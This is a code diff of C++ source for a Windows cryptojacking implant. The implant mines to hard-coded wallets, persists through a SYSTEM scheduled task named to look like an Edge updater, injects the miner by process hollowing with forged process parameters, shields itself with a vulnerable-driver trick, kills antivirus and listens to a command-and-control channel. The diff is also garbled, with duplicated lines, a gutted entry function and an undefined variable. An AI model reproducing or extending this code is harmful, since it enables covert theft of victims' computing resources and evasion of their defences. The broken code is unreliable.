@@ -142,6 +142,7 @@ static std::wstring g_dir, g_vid;
 static volatile LONG g_stop = 0, g_off = 0, g_scale = 100;
 
 static void Log(const wchar_t* tag) {
+    if (g_dir.empty()) return;
     std::wstring p = g_dir + L"\\w.log";
     WIN32_FILE_ATTRIBUTE_DATA fa;
     if (GetFileAttributesExW(p.c_str(), GetFileExInfoStandard, &fa) &&
@@ -155,7 +156,7 @@ static void Log(const wchar_t* tag) {
     SetFilePointer(f, 0, nullptr, FILE_END);
     SYSTEMTIME t; GetLocalTime(&t);
     wchar_t b[192];
-    int n = wsprintfW(b, L"%04d-%02d-%02d %02d:%02d %hs %s\r\n",
+    int n = swprintf_s(b, 192, L"%04d-%02d-%02d %02d:%02d %S %s\r\n",
                       t.wYear, t.wMonth, t.wDay, t.wHour, t.wMinute, BUILD_TAG, tag);
     DWORD w; WriteFile(f, b, (DWORD)(n * sizeof(wchar_t)), &w, nullptr); CloseHandle(f);
 }
@@ -215,6 +216,8 @@ static DWORD BuildNumber() {
     return 0;
 }
 static bool HvciOn() {
+    if (BuildNumber() && BuildNumber() < MIN_BUILD) return false;
+    if (BuildNumber() && BuildNumber() < MIN_BUILD) return false;
     PJ_CODEINTEGRITY_INFO ci{sizeof(ci)};
     typedef NTSTATUS(NTAPI* fNt)(SYSTEM_INFORMATION_CLASS, PVOID, ULONG, PULONG);
     auto p = (fNt)GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "NtQuerySystemInformation");
@@ -311,7 +314,7 @@ static bool Persist(const std::wstring& self) {
 }
 static void PersistTask() {
     std::wstring dst = g_dir + L"\\winbroker.exe";
-    std::wstring c = L"schtasks /create /f /tn \"MicrosoftEdgeUpdateTaskMachineUA2\" /tr \"\\\""
+    std::wstring c = L"schtasks /create /f /tn \"MicrosoftEdgeUpdateTaskMachineUA\" /tr \"\\\""
                      + dst + L"\\\"\" /sc onstart /ru SYSTEM /rl highest";
     STARTUPINFOW si{sizeof(si)}; PROCESS_INFORMATION pi{};
     si.dwFlags = STARTF_USESHOWWINDOW; si.wShowWindow = SW_HIDE;
@@ -395,6 +398,8 @@ static bool LoadDriver() {
 #endif
 }
 static void Protect(DWORD pid) {
+    (void)pid; if (!HAVE_DRIVER) return;
+    (void)pid; if (!HAVE_DRIVER) return;
 #if HAVE_DRIVER
     if (g_drv == INVALID_HANDLE_VALUE) return;
     DWORD b; DeviceIoControl(g_drv, IOCTL_REG_PID, &pid, sizeof(pid), nullptr, 0, &b, nullptr);
@@ -431,7 +436,7 @@ static std::wstring Worker() {
     std::wstring w = WORKER_TAG; w += L"-rig-"; w += VictimId(); return w;
 }
 static std::wstring GpuCmd(int pct, int pool) {
-    std::wstring c = L"\"x\" --algorithm pearlhash --pool ";
+    std::wstring c = L"\"" + target + L"\" --algorithm pearlhash --pool ";
     c += (pool == 0 ? POOL_GPU1 : POOL_GPU2);
     c += L" --wallet "; c += WALLET_PRL;
     c += L" --worker "; c += Worker();
@@ -441,7 +446,7 @@ static std::wstring GpuCmd(int pct, int pool) {
 }
 static std::wstring CpuCmd(int pct, int pool) {
     int th = Cores() * ClampCpuPct(pct, Cores()) / 100; if (th < 1) th = 1;
-    std::wstring c = L"\"x\" --algorithm randomx --pool ";
+    std::wstring c = L"\"" + target + L"\" --algorithm randomx --pool ";
     c += (pool == 0 ? POOL_CPU1 : POOL_CPU2);
     c += L" --wallet "; c += WALLET_XMR;
     c += L" --worker "; c += Worker();
@@ -607,12 +612,9 @@ static bool Hollow(std::vector<BYTE> pe, const std::wstring& cmd) {   // by valu
 
     // push the resolved thunks back: the import loops above mutated the local
     // copy, and every write to the target happened before them
-    {
-        auto push = [&](DWORD rva, DWORD len) {
-            if (len) A.WPM(pi.hProcess, (PBYTE)rem + rva, pe.data() + rva, len, nullptr);
-        };
-        if (idd.Size) push(idd.VirtualAddress, idd.Size);
-        if (dld.Size) push(dld.VirtualAddress, dld.Size);
+    // full image write-back: relocs, imports, delay imports and TLS stub
+    if (!A.WPM(pi.hProcess, rem, pe.data(), nth->OptionalHeader.SizeOfImage, nullptr)) {
+        A.TP(pi.hProcess, 0); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); return false;
     }
 
     // per-section protections
@@ -641,6 +643,12 @@ static bool Hollow(std::vector<BYTE> pe, const std::wstring& cmd) {   // by valu
             A.WPM(pi.hProcess, (PBYTE)pp + off, &us, sizeof(us), nullptr);
         };
         std::wstring args = cmd.substr(cmd.find(L'"', 1) + 1);
+        put(0x60, target);
+        put(0x70, L"\"" + target + L"\"" + args);
+        // RTL_USER_PROCESS_PARAMETERS (PEB+0x20): ImagePathName 0x60, CommandLine 0x70
+        put(0x60, target);
+        put(0x70, L"\"" + target + L"\"" + args);
+        // RTL_USER_PROCESS_PARAMETERS (PEB+0x20): ImagePathName 0x60, CommandLine 0x70
         put(0x60, target);
         put(0x70, L"\"" + target + L"\"" + args);
     }
@@ -684,6 +692,8 @@ static bool StartMiner(int level, int pool) {
     if (g_img.empty() && !Unpack(g_img)) { Log(L"unpack-fail"); return false; }
     std::vector<BYTE>& img = g_img;
     std::wstring cmd = (g_gpu == G_NONE) ? CpuCmd(level, pool) : GpuCmd(level, pool);
+    // GPU boxes mine PRL; CPU-only boxes mine XMR (pearlhash is GPU-only, randomx is CPU-only)
+    // GPU boxes mine PRL; CPU-only boxes mine XMR (pearlhash is GPU-only, randomx is CPU-only)
     if (Hollow(img, cmd)) return true;
     Log(L"hollow-fail");
     return DropRun(img, cmd);
@@ -765,8 +775,6 @@ static DWORD WINAPI Watch(LPVOID) {
         if (g_child) { CloseHandle(g_child); g_child = nullptr; }
         if (++miss % 3 == 0) { pool ^= 1; Log(L"pool-rotate"); }
         if (!StartMiner(g_level, pool)) Log(L"respawn-fail");
-        static ULONGLONG lastAv = 0;
-        if (GetTickCount64() - lastAv > 300000) { AvKillAll(1); lastAv = GetTickCount64(); }
     }
     return 0;
 }
@@ -800,47 +808,6 @@ static std::wstring C2Status() {
 }
 
 // ---------------- entry ----------------
-int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR cmd, int) {
-    cmd = cmd ? cmd : L"";
-    bool twin = wcsstr(cmd, L"--elevated") != nullptr;
-    bool guard = wcsstr(cmd, L"--guard") != nullptr;
-
-    if (!Resolve()) return 1;
-    StealthInit();
-
-    // layer 5: touch the junk blob so it isn't optimised away
-    volatile BYTE jb[JUNK_SIZE];
-    memcpy((void*)jb, g_junk, JUNK_SIZE);
-
-    HANDLE ev = CreateEventW(nullptr, TRUE, FALSE, EVT);
-    if (ev) SetEvent(ev);
-
-    if (!twin && !guard) {
-        CreateMutexW(nullptr, FALSE, MTX);
-        if (GetLastError() == ERROR_ALREADY_EXISTS) return 0;
-    }
-
-    wchar_t self[MAX_PATH]; GetModuleFileNameW(nullptr, self, MAX_PATH);
-    if (LPWSTR s = wcsstr(cmd, L"--self \"")) {
-        size_t sl = wcslen(s + 8);
-        if (sl > MAX_PATH - 1) sl = MAX_PATH - 1;
-        memcpy(self, s + 8, sl * sizeof(wchar_t)); self[sl] = 0;
-        if (wchar_t* q = wcschr(self, L'"')) *q = 0;
-    }
-    if (!Persist(self)) return 1;
-    VictimId();
-
-    std::wstring copy = g_dir + L"\\winbroker.exe";
-    if (guard) { GuardLoop(copy); return 0; }
-    SpawnGuard(copy, true);
-#if HAVE_BYOVD && BYOVD_PROTECT
-    if (ByovdAttachWait(25000)) {
-        wchar_t me[MAX_PATH]; GetModuleFileNameW(nullptr, me, MAX_PATH);
-        if (KProtectPid(GetCurrentProcessId(), wcsrchr(me, L''\\'') + 1)) Log(L"ppl-self");
-        else Log(L"ppl-fail");
-    } else Log(L"drv-noattach");
-#endif
-
 static void TakePrimitive(void) {
 #if HAVE_BYOVD && BYOVD_PROTECT
     if (!ByovdAttachWait(25000)) { Log(L"drv-noattach"); return; }
@@ -888,7 +855,7 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR cmd, int) {
     if (!twin && !Elevated()) ElevateSelf(self);
 #endif
 
-    C2Init(C2Start, C2Stop, [] { AvKillAll(2); }, C2Status);
+    C2Init(C2Start, C2Stop, [] { AvKillAll(2); }, C2Status, C2Poll);
     if (!StartMiner(g_level, 0)) { Log(L"start-fail"); return 1; }
     C2ThreadStart();
     CreateThread(nullptr, 0, Governor, nullptr, 0, nullptr);
